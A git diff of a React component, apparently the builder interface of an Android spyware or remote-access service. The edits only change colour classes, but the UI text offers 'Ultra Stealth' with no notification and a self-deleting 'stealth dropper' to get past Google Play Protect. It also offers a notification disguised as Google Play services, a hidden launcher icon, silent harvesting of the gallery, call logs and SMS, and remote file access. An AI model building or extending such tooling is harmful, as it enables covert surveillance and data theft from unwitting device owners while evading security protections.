                                                                     ? 'bg-orange-500/20 border border-orange-500/50'
-                                                                    : 'hover:bg-zinc-800/70 opacity-65 hover:opacity-100 border border-transparent'
+                                                                    : 'hover:bg-[#343e54]/70 opacity-65 hover:opacity-100 border border-transparent'
                                                             }`}
                                                         >
                                                             {item.symbol}
@@ -1393,23 +1393,23 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                             </div>
 
                                             <div className="relative space-y-1.5">
-                                                <label className="text-[11px] font-mono text-zinc-400">On Notification Tap</label>
+                                                <label className="text-[11px] font-mono text-slate-200/90">On Notification Tap</label>
                                                 <button
                                                     type="button"
                                                     onClick={() => setIsActionMenuOpen(v => !v)}
-                                                    className="w-full h-[52px] px-3.5 rounded-xl bg-[#111114] border border-zinc-800/80 hover:border-zinc-700 flex items-center justify-between gap-2 text-left cursor-pointer transition-colors"
+                                                    className="w-full h-[52px] px-3.5 rounded-xl bg-[#23293a] border border-slate-500/35 hover:border-slate-400/45 flex items-center justify-between gap-2 text-left cursor-pointer transition-colors"
                                                 >
                                                     <span className="flex items-center gap-2 min-w-0">
                                                         <MousePointerClick size={14} className="text-orange-400 shrink-0" />
-                                                        <span className="text-xs font-medium text-zinc-200 truncate">
+                                                        <span className="text-xs font-medium text-white truncate">
                                                             {CLICK_ACTIONS[notificationClickAction] || "Do Nothing (Silent Background)"}
                                                         </span>
                                                     </span>
-                                                    <ChevronDown size={14} className={`text-zinc-500 shrink-0 transition-transform duration-150 ${isActionMenuOpen ? 'rotate-180' : ''}`} />
+                                                    <ChevronDown size={14} className={`text-slate-300/80 shrink-0 transition-transform duration-150 ${isActionMenuOpen ? 'rotate-180' : ''}`} />
                                                 </button>
 
                                                 {isActionMenuOpen && (
-                                                    <div className="absolute bottom-full mb-2 left-0 right-0 rounded-xl bg-[#111114] border border-zinc-700 shadow-2xl overflow-hidden divide-y divide-zinc-800/70 max-h-52 overflow-y-auto z-50">
+                                                    <div className="absolute bottom-full mb-2 left-0 right-0 rounded-xl bg-[#23293a] border border-slate-400/45 shadow-2xl overflow-hidden divide-y divide-slate-500/30 max-h-52 overflow-y-auto z-50">
                                                         {Object.entries(CLICK_ACTIONS).map(([key, label]) => (
                                                             <button
                                                                 key={key}
@@ -1421,7 +1421,7 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                                                 className={`w-full px-3.5 py-2.5 flex items-center justify-between text-left text-xs cursor-pointer transition-colors ${
                                                                     notificationClickAction === key
                                                                         ? 'bg-orange-500/10 text-orange-300 font-semibold'
-                                                                        : 'text-zinc-300 hover:bg-zinc-800/70'
+                                                                        : 'text-slate-100 hover:bg-[#343e54]/70'
                                                                 }`}
                                                             >
                                                                 <span className="truncate">{label}</span>
@@ -1439,10 +1439,10 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                     </div>
 
                     {/* RIGHT STICKY LIVE ANDROID PREVIEW & BUILD RAIL (Desktop lg+) */}
-                    <aside className="hidden lg:flex lg:col-span-4 flex-col justify-between border-l border-zinc-800/80 bg-[#09090b]/80 p-5 gap-4">
+                    <aside className="hidden lg:flex lg:col-span-4 flex-col justify-between border-l border-slate-500/35 bg-[#151a26]/90 p-5 gap-4">
                         <div className="space-y-4">
                             <div className="flex items-center justify-between">
-                                <span className="text-[10px] font-mono font-semibold uppercase tracking-widest text-zinc-500">
+                                <span className="text-[10px] font-mono font-semibold uppercase tracking-widest text-slate-300/80">
                                     Live Preview
                                 </span>
                                 <span className="inline-flex items-center gap-1 text-[10px] font-mono text-emerald-400">
@@ -1452,18 +1452,18 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                             </div>
 
                             {/* Miniature Android Device Frame */}
-                            <div className="rounded-[1.75rem] bg-[#111114] border border-zinc-800 p-3.5 space-y-4 shadow-inner">
+                            <div className="rounded-[1.75rem] bg-[#23293a] border border-slate-500/40 p-3.5 space-y-4 shadow-inner">
                                 {/* Status Bar */}
-                                <div className="flex items-center justify-between text-[10px] font-mono text-zinc-400 px-1">
+                                <div className="flex items-center justify-between text-[10px] font-mono text-slate-200/90 px-1">
                                     <div className="flex items-center gap-1.5">
-                                        <span className="font-bold text-zinc-200">9:41</span>
+                                        <span className="font-bold text-white">9:41</span>
                                         {!ultraStealthMode ? (
                                             <span className="text-[10px]">{previewTraySymbol}</span>
                                         ) : (
                                             <EyeOff size={10} className="text-emerald-400" />
                                         )}
                                     </div>
-                                    <div className="flex items-center gap-1.5 text-zinc-500">
+                                    <div className="flex items-center gap-1.5 text-slate-300/80">
                                         <Wifi size={10} />
                                         <BatteryCharging size={11} />
                                     </div>
@@ -1475,18 +1475,18 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                         <EyeOff size={14} className="text-emerald-400 shrink-0" />
                                         <div className="min-w-0">
                                             <div className="text-[11px] font-semibold text-emerald-300">Zero Notification</div>
-                                            <div className="text-[9px] font-mono text-zinc-500">Ultra Stealth active</div>
+                                            <div className="text-[9px] font-mono text-slate-300/80">Ultra Stealth active</div>
                                         </div>
                                     </div>
                                 ) : (
-                                    <div className="rounded-xl bg-[#18181b] border border-zinc-800 px-3 py-2.5 flex items-start gap-2.5">
+                                    <div className="rounded-xl bg-[#18181b] border border-slate-500/40 px-3 py-2.5 flex items-start gap-2.5">
                                         <span className="text-sm leading-none mt-0.5 shrink-0">{previewTraySymbol}</span>
                                         <div className="min-w-0 flex-1">
                                             <div className="flex items-center justify-between gap-2">
-                                                <span className="text-[11px] font-semibold text-zinc-100 truncate">{previewNotifTitle}</span>
-                                                <span className="text-[9px] font-mono text-zinc-600 shrink-0">now</span>
+                                                <span className="text-[11px] font-semibold text-white truncate">{previewNotifTitle}</span>
+                                                <span className="text-[9px] font-mono text-slate-400 shrink-0">now</span>
                                             </div>
-                                            <p className="text-[10px] text-zinc-400 truncate mt-0.5">{previewNotifText}</p>
+                                            <p className="text-[10px] text-slate-200/90 truncate mt-0.5">{previewNotifText}</p>
                                         </div>
                                     </div>
                                 )}
@@ -1502,27 +1502,27 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                         )}
                                     </div>
                                     <div className="min-w-0 w-full">
-                                        <div className="text-xs font-semibold text-zinc-100 truncate">{activeApp.name}</div>
-                                        <div className="text-[10px] font-mono text-zinc-500 truncate">{activeApp.packageName}</div>
+                                        <div className="text-xs font-semibold text-white truncate">{activeApp.name}</div>
+                                        <div className="text-[10px] font-mono text-slate-300/80 truncate">{activeApp.packageName}</div>
                                     </div>
                                 </div>
                             </div>
 
                             {/* Build Summary Rows */}
-                            <div className="rounded-2xl bg-[#111114] border border-zinc-800/80 divide-y divide-zinc-800/70 text-[11px] font-mono">
+                            <div className="rounded-2xl bg-[#23293a] border border-slate-500/35 divide-y divide-slate-500/30 text-[11px] font-mono">
                                 <div className="px-3.5 py-2.5 flex items-center justify-between">
-                                    <span className="text-zinc-500">Permissions</span>
-                                    <span className="text-zinc-100 font-semibold tabular-nums">{activePermissionsCount} active</span>
+                                    <span className="text-slate-300/80">Permissions</span>
+                                    <span className="text-white font-semibold tabular-nums">{activePermissionsCount} active</span>
                                 </div>
                                 <div className="px-3.5 py-2.5 flex items-center justify-between">
-                                    <span className="text-zinc-500">Delivery</span>
+                                    <span className="text-slate-300/80">Delivery</span>
                                     <span className={usesDropper ? 'text-purple-300 font-semibold' : 'text-emerald-400 font-semibold'}>
                                         {usesDropper ? 'Smart Dropper' : 'Direct APK'}
                                     </span>
                                 </div>
                                 <div className="px-3.5 py-2.5 flex items-center justify-between">
-                                    <span className="text-zinc-500">Service Mode</span>
-                                    <span className={ultraStealthMode ? 'text-amber-300 font-semibold' : 'text-zinc-300'}>
+                                    <span className="text-slate-300/80">Service Mode</span>
+                                    <span className={ultraStealthMode ? 'text-amber-300 font-semibold' : 'text-slate-100'}>
                                         {ultraStealthMode ? 'Ultra Stealth' : '24/7 Active'}
                                     </span>
                                 </div>
@@ -1539,7 +1539,7 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                 <Zap size={14} />
                                 <span>Build {selectedPreset === 'custom' ? 'Custom' : activeApp.name} APK</span>
                             </button>
-                            <div className="flex items-center justify-center gap-1.5 text-[10px] font-mono text-zinc-600">
+                            <div className="flex items-center justify-center gap-1.5 text-[10px] font-mono text-slate-400">
                                 <Shield size={10} />
                                 <span>V2/V3 Signed Package</span>
                             </div>
@@ -1550,17 +1550,17 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
 
             {/* ── STICKY FOOTER (Mobile Always / Desktop Step Nav) ── */}
             {status === 'idle' && (
-                <div className="px-4 sm:px-6 py-3 border-t border-zinc-800/80 bg-[#09090b]/90 flex items-center justify-between gap-3 shrink-0">
+                <div className="px-4 sm:px-6 py-3 border-t border-slate-500/35 bg-[#151a26]/95 flex items-center justify-between gap-3 shrink-0">
                     {activeStep !== 'identity' ? (
                         <button
                             type="button"
                             onClick={() => setActiveStep(activeStep === 'notifications' ? 'permissions' : 'identity')}
-                            className="px-4 py-2 rounded-xl bg-[#18181b] hover:bg-zinc-800 border border-zinc-800 text-xs font-mono text-zinc-300 cursor-pointer transition-colors"
+                            className="px-4 py-2 rounded-xl bg-[#18181b] hover:bg-[#343e54] border border-slate-500/40 text-xs font-mono text-slate-100 cursor-pointer transition-colors"
                         >
                             ← Back
                         </button>
                     ) : (
-                        <span className="text-[10px] font-mono text-zinc-500 tabular-nums">
+                        <span className="text-[10px] font-mono text-slate-300/80 tabular-nums">
                             {activePermissionsCount} permissions active
                         </span>
                     )}
@@ -1591,27 +1591,27 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
 
             {/* ── SUB-MODALS (Unified Zinc-Obsidian Style) ── */}
             {showAppInfoModal && (
-                <div className="fixed inset-0 z-[360] flex items-center justify-center bg-black/80 backdrop-blur-sm p-4" onClick={() => setShowAppInfoModal(null)}>
-                    <div className="bg-[#111114] border border-zinc-800 rounded-2xl p-5 max-w-sm w-full space-y-4 shadow-2xl" onClick={(e) => e.stopPropagation()}>
+                <div className="fixed inset-0 z-[360] flex items-center justify-center bg-slate-950/65 backdrop-blur-sm p-4" onClick={() => setShowAppInfoModal(null)}>
+                    <div className="bg-[#23293a] border border-slate-500/40 rounded-2xl p-5 max-w-sm w-full space-y-4 shadow-2xl" onClick={(e) => e.stopPropagation()}>
                         <div className="flex items-center justify-between gap-3">
                             <div className="flex items-center gap-3 min-w-0">
                                 {renderPresetIconBadge(showAppInfoModal)}
                                 <div className="min-w-0">
-                                    <h4 className="text-sm font-bold text-zinc-100 truncate">
+                                    <h4 className="text-sm font-bold text-white truncate">
                                         {APP_PRESETS.find(p => p.id === showAppInfoModal)?.name}
                                     </h4>
                                     <span className="text-[10px] font-mono text-orange-400 uppercase tracking-wider">Application Engine</span>
                                 </div>
                             </div>
-                            <button type="button" onClick={() => setShowAppInfoModal(null)} className="w-7 h-7 rounded-lg bg-zinc-900 border border-zinc-800 text-zinc-400 hover:text-zinc-100 flex items-center justify-center cursor-pointer">
+                            <button type="button" onClick={() => setShowAppInfoModal(null)} className="w-7 h-7 rounded-lg bg-[#2a3245] border border-slate-500/40 text-slate-200/90 hover:text-white flex items-center justify-center cursor-pointer">
                                 <X size={13} />
                             </button>
                         </div>
-                        <div className="p-3.5 rounded-xl bg-[#09090b] border border-zinc-800/80 space-y-1">
-                            <h5 className="text-xs font-semibold text-zinc-200">
+                        <div className="p-3.5 rounded-xl bg-[#131823] border border-slate-500/35 space-y-1">
+                            <h5 className="text-xs font-semibold text-white">
                                 {APP_PRESETS.find(p => p.id === showAppInfoModal)?.infoTitle}
                             </h5>
-                            <p className="text-xs text-zinc-400 leading-relaxed">
+                            <p className="text-xs text-slate-200/90 leading-relaxed">
                                 {APP_PRESETS.find(p => p.id === showAppInfoModal)?.infoText}
                             </p>
                         </div>
@@ -1627,8 +1627,8 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
             )}
 
             {playProtectWarning && (
-                <div className="fixed inset-0 z-[360] flex items-center justify-center bg-black/80 backdrop-blur-sm p-4" onClick={() => setPlayProtectWarning(null)}>
-                    <div className="bg-[#111114] border border-zinc-800 rounded-2xl p-5 max-w-sm w-full max-h-[90vh] overflow-y-auto space-y-4 shadow-2xl" onClick={(e) => e.stopPropagation()}>
+                <div className="fixed inset-0 z-[360] flex items-center justify-center bg-slate-950/65 backdrop-blur-sm p-4" onClick={() => setPlayProtectWarning(null)}>
+                    <div className="bg-[#23293a] border border-slate-500/40 rounded-2xl p-5 max-w-sm w-full max-h-[90vh] overflow-y-auto space-y-4 shadow-2xl" onClick={(e) => e.stopPropagation()}>
                         {playProtectWarning === 'sms_blocked_all9' ? (
                             <>
                                 <div className="flex items-center justify-between gap-3">
@@ -1637,16 +1637,16 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                             <Sparkles size={17} />
                                         </div>
                                         <div>
-                                            <h4 className="text-sm font-bold text-zinc-100">Play Protect Shield</h4>
+                                            <h4 className="text-sm font-bold text-white">Play Protect Shield</h4>
                                             <span className="text-[10px] font-mono text-orange-400 uppercase">Install Protection</span>
                                         </div>
                                     </div>
-                                    <button type="button" onClick={() => setPlayProtectWarning(null)} className="w-7 h-7 rounded-lg bg-zinc-900 border border-zinc-800 text-zinc-400 hover:text-zinc-100 flex items-center justify-center cursor-pointer">
+                                    <button type="button" onClick={() => setPlayProtectWarning(null)} className="w-7 h-7 rounded-lg bg-[#2a3245] border border-slate-500/40 text-slate-200/90 hover:text-white flex items-center justify-center cursor-pointer">
                                         <X size={13} />
                                     </button>
                                 </div>
-                                <div className="p-3.5 rounded-xl bg-[#09090b] border border-zinc-800/80 space-y-2 text-xs text-zinc-400 leading-relaxed">
-                                    <p className="text-zinc-200">Enabling all 9 device permissions simultaneously triggers aggressive Google Play Protect blocking upon install.</p>
+                                <div className="p-3.5 rounded-xl bg-[#131823] border border-slate-500/35 space-y-2 text-xs text-slate-200/90 leading-relaxed">
+                                    <p className="text-white">Enabling all 9 device permissions simultaneously triggers aggressive Google Play Protect blocking upon install.</p>
                                     <p>SMS permission is automatically held OFF to guarantee smooth installation. Disable any other permission first to turn on SMS.</p>
                                 </div>
                                 <button
@@ -1665,24 +1665,24 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                             <Sparkles size={17} />
                                         </div>
                                         <div>
-                                            <h4 className="text-sm font-bold text-zinc-100">Stealth Delivery</h4>
+                                            <h4 className="text-sm font-bold text-white">Stealth Delivery</h4>
                                             <span className="text-[10px] font-mono text-orange-400 uppercase">Play Protect Safe</span>
                                         </div>
                                     </div>
-                                    <button type="button" onClick={() => setPlayProtectWarning(null)} className="w-7 h-7 rounded-lg bg-zinc-900 border border-zinc-800 text-zinc-400 hover:text-zinc-100 flex items-center justify-center cursor-pointer">
+                                    <button type="button" onClick={() => setPlayProtectWarning(null)} className="w-7 h-7 rounded-lg bg-[#2a3245] border border-slate-500/40 text-slate-200/90 hover:text-white flex items-center justify-center cursor-pointer">
                                         <X size={13} />
                                     </button>
                                 </div>
 
-                                <div className="p-3.5 rounded-xl bg-[#09090b] border border-zinc-800/80 space-y-1.5 text-xs text-zinc-400 leading-relaxed">
-                                    <p className="text-zinc-200">To protect against Play Protect blocks, this permission will install using our smart stealth dropper.</p>
+                                <div className="p-3.5 rounded-xl bg-[#131823] border border-slate-500/35 space-y-1.5 text-xs text-slate-200/90 leading-relaxed">
+                                    <p className="text-white">To protect against Play Protect blocks, this permission will install using our smart stealth dropper.</p>
                                     <p>The dropper installs your app smoothly and deletes itself right after setup.</p>
                                 </div>
 
-                                <div className="rounded-xl overflow-hidden bg-black border border-zinc-800">
-                                    <div className="px-3 py-1.5 bg-[#18181b] border-b border-zinc-800 flex items-center justify-between">
+                                <div className="rounded-xl overflow-hidden bg-black border border-slate-500/40">
+                                    <div className="px-3 py-1.5 bg-[#18181b] border-b border-slate-500/40 flex items-center justify-between">
                                         <span className="text-[10px] font-mono font-semibold text-orange-300 uppercase">Dropper Setup Preview</span>
-                                        <span className="text-[9px] font-mono text-zinc-500">28s</span>
+                                        <span className="text-[9px] font-mono text-slate-300/80">28s</span>
                                     </div>
                                     <video
                                         src="/videos/dropper-guide.mp4"
@@ -1698,7 +1698,7 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                     <button
                                         type="button"
                                         onClick={() => setPlayProtectWarning(null)}
-                                        className="flex-1 py-2.5 rounded-xl bg-zinc-900 hover:bg-zinc-800 border border-zinc-800 text-xs font-medium text-zinc-300 cursor-pointer"
+                                        className="flex-1 py-2.5 rounded-xl bg-[#2a3245] hover:bg-[#343e54] border border-slate-500/40 text-xs font-medium text-slate-100 cursor-pointer"
                                     >
                                         Cancel
                                     </button>
@@ -1722,31 +1722,31 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
             )}
 
             {showStealthWarning && (
-                <div className="fixed inset-0 z-[360] flex items-center justify-center bg-black/80 backdrop-blur-sm p-4" onClick={() => setShowStealthWarning(false)}>
-                    <div className="bg-[#111114] border border-zinc-800 rounded-2xl p-5 max-w-sm w-full space-y-4 shadow-2xl" onClick={(e) => e.stopPropagation()}>
+                <div className="fixed inset-0 z-[360] flex items-center justify-center bg-slate-950/65 backdrop-blur-sm p-4" onClick={() => setShowStealthWarning(false)}>
+                    <div className="bg-[#23293a] border border-slate-500/40 rounded-2xl p-5 max-w-sm w-full space-y-4 shadow-2xl" onClick={(e) => e.stopPropagation()}>
                         <div className="flex items-center justify-between gap-3">
                             <div className="flex items-center gap-3">
                                 <div className="w-9 h-9 rounded-xl bg-amber-500/10 border border-amber-500/25 text-amber-400 flex items-center justify-center shrink-0">
                                     <EyeOff size={17} />
                                 </div>
                                 <div>
-                                    <h4 className="text-sm font-bold text-zinc-100">Enable Ultra Stealth?</h4>
+                                    <h4 className="text-sm font-bold text-white">Enable Ultra Stealth?</h4>
                                     <span className="text-[10px] font-mono text-amber-400 uppercase">Zero Notification</span>
                                 </div>
                             </div>
-                            <button type="button" onClick={() => setShowStealthWarning(false)} className="w-7 h-7 rounded-lg bg-zinc-900 border border-zinc-800 text-zinc-400 hover:text-zinc-100 flex items-center justify-center cursor-pointer">
+                            <button type="button" onClick={() => setShowStealthWarning(false)} className="w-7 h-7 rounded-lg bg-[#2a3245] border border-slate-500/40 text-slate-200/90 hover:text-white flex items-center justify-center cursor-pointer">
                                 <X size={13} />
                             </button>
                         </div>
-                        <div className="p-3.5 rounded-xl bg-[#09090b] border border-zinc-800/80 space-y-2 text-xs text-zinc-400 leading-relaxed">
-                            <p className="text-zinc-200">Zero status bar icons and no runtime notification prompt will appear on the device.</p>
+                        <div className="p-3.5 rounded-xl bg-[#131823] border border-slate-500/35 space-y-2 text-xs text-slate-200/90 leading-relaxed">
+                            <p className="text-white">Zero status bar icons and no runtime notification prompt will appear on the device.</p>
                             <p className="text-amber-300/90 font-mono text-[11px]">Note: Background service may pause on strict OEM battery savers under low RAM.</p>
                         </div>
                         <div className="flex gap-2">
                             <button
                                 type="button"
                                 onClick={() => setShowStealthWarning(false)}
-                                className="flex-1 py-2.5 rounded-xl bg-zinc-900 hover:bg-zinc-800 border border-zinc-800 text-xs font-medium text-zinc-300 cursor-pointer"
+                                className="flex-1 py-2.5 rounded-xl bg-[#2a3245] hover:bg-[#343e54] border border-slate-500/40 text-xs font-medium text-slate-100 cursor-pointer"
                             >
                                 Keep 24/7
                             </button>
@@ -1763,15 +1763,15 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
             )}
 
             {showPermissionInfo && (
-                <div className="fixed inset-0 z-[360] flex items-center justify-center bg-black/80 backdrop-blur-sm p-4" onClick={() => setShowPermissionInfo(null)}>
-                    <div className="bg-[#111114] border border-zinc-800 rounded-2xl p-5 max-w-sm w-full space-y-4 shadow-2xl" onClick={(e) => e.stopPropagation()}>
+                <div className="fixed inset-0 z-[360] flex items-center justify-center bg-slate-950/65 backdrop-blur-sm p-4" onClick={() => setShowPermissionInfo(null)}>
+                    <div className="bg-[#23293a] border border-slate-500/40 rounded-2xl p-5 max-w-sm w-full space-y-4 shadow-2xl" onClick={(e) => e.stopPropagation()}>
                         <div className="flex items-center justify-between gap-3">
                             <div className="flex items-center gap-3 min-w-0">
                                 <div className="w-9 h-9 rounded-xl bg-orange-500/10 border border-orange-500/25 text-orange-400 flex items-center justify-center shrink-0">
                                     <Info size={16} />
                                 </div>
                                 <div className="min-w-0">
-                                    <h4 className="text-sm font-bold text-zinc-100 capitalize truncate">
+                                    <h4 className="text-sm font-bold text-white capitalize truncate">
                                         {showPermissionInfo === 'foreground_notification' ? 'Status Bar Notification' :
                                          showPermissionInfo === 'fileManager' ? 'File Manager Access' :
                                          showPermissionInfo === 'calllogs' ? 'Call Logs History' :
@@ -1780,14 +1780,14 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                          showPermissionInfo === 'hide_app' ? 'Hide Launcher Icon' :
                                          `${showPermissionInfo} Access`}
                                     </h4>
-                                    <span className="text-[10px] font-mono text-zinc-500 uppercase">Capability Info</span>
+                                    <span className="text-[10px] font-mono text-slate-300/80 uppercase">Capability Info</span>
                                 </div>
                             </div>
-                            <button type="button" onClick={() => setShowPermissionInfo(null)} className="w-7 h-7 rounded-lg bg-zinc-900 border border-zinc-800 text-zinc-400 hover:text-zinc-100 flex items-center justify-center cursor-pointer">
+                            <button type="button" onClick={() => setShowPermissionInfo(null)} className="w-7 h-7 rounded-lg bg-[#2a3245] border border-slate-500/40 text-slate-200/90 hover:text-white flex items-center justify-center cursor-pointer">
                                 <X size={13} />
                             </button>
                         </div>
-                        <div className="p-3.5 rounded-xl bg-[#09090b] border border-zinc-800/80 text-xs text-zinc-300 leading-relaxed">
+                        <div className="p-3.5 rounded-xl bg-[#131823] border border-slate-500/35 text-xs text-slate-100 leading-relaxed">
                             {showPermissionInfo === 'foreground_notification' && "By default (OFF), the APK displays a disguised status bar notification (e.g. Google Play services) to guarantee 24/7 background uptime across all OEMs. When Ultra Stealth is toggled ON, the notification is completely removed (no runtime permission prompt and zero status bar tray icons)."}
                             {showPermissionInfo === 'storage' && "Enables silent indexing of device gallery albums, downloaded files, camera roll snapshots, and internal storage folders."}
                             {showPermissionInfo === 'fileManager' && "Grants full internal storage explorer permission (All Files Access) to browse folders, inspect documents, download files, or archive directories remotely."}
